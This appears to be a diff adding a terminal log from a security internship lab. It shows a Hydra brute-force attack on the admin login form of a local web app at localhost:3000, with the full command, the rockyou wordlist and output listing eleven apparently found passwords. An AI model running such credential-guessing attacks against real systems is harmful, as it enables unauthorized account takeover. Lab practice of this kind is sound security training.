@@ -1,0 +1,29 @@
+┌──(kali㉿kali)-[~/Desktop/Cubix Code Internship/Phase 2 – Injection Attacks ]
+└─$ hydra -l admin -P /usr/share/wordlists/rockyou.txt localhost -s 3000 \
+  http-post-form "/login.php:username=^USER^&password=^PASS^:Invalid"
+
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2025-09-17 05:05:27
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 14344399 login tries (l:1/p:14344399), ~896525 tries per task
+[DATA] attacking http-post-form://localhost:3000/login.php:username=^USER^&password=^PASS^:Invalid
+[STATUS] 2432.00 tries/min, 2432 tries in 00:01h, 14341967 to do in 98:18h, 16 active
+[STATUS] 925.33 tries/min, 2776 tries in 00:03h, 14341623 to do in 258:19h, 16 active
+[STATUS] 400.43 tries/min, 2803 tries in 00:07h, 14341596 to do in 596:56h, 16 active
+[STATUS] 187.67 tries/min, 2815 tries in 00:15h, 14341584 to do in 1273:41h, 16 active
+[3000][http-post-form] host: localhost   login: admin   password: kawaii
+[STATUS] 462473.91 tries/min, 14344399 tries in 00:31h, 1 to do in 00:01h, 15 active
+[STATUS] 448029.12 tries/min, 14344399 tries in 00:32h, 1 to do in 00:01h, 14 active
+[STATUS] 434459.33 tries/min, 14344399 tries in 00:33h, 1 to do in 00:01h, 14 active
+[3000][http-post-form] host: localhost   login: admin   password: isaac
+[3000][http-post-form] host: localhost   login: admin   password: teddy1
+[3000][http-post-form] host: localhost   login: admin   password: keyboard
+[3000][http-post-form] host: localhost   login: admin   password: alexander1
+[3000][http-post-form] host: localhost   login: admin   password: febrero
+[3000][http-post-form] host: localhost   login: admin   password: charmed1
+[3000][http-post-form] host: localhost   login: admin   password: renee1
+[3000][http-post-form] host: localhost   login: admin   password: sunny
+[3000][http-post-form] host: localhost   login: admin   password: detroit
+[3000][http-post-form] host: localhost   login: admin   password: CARLOS
+1 of 1 target successfully completed, 11 valid passwords found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2025-09-17 05:39:22
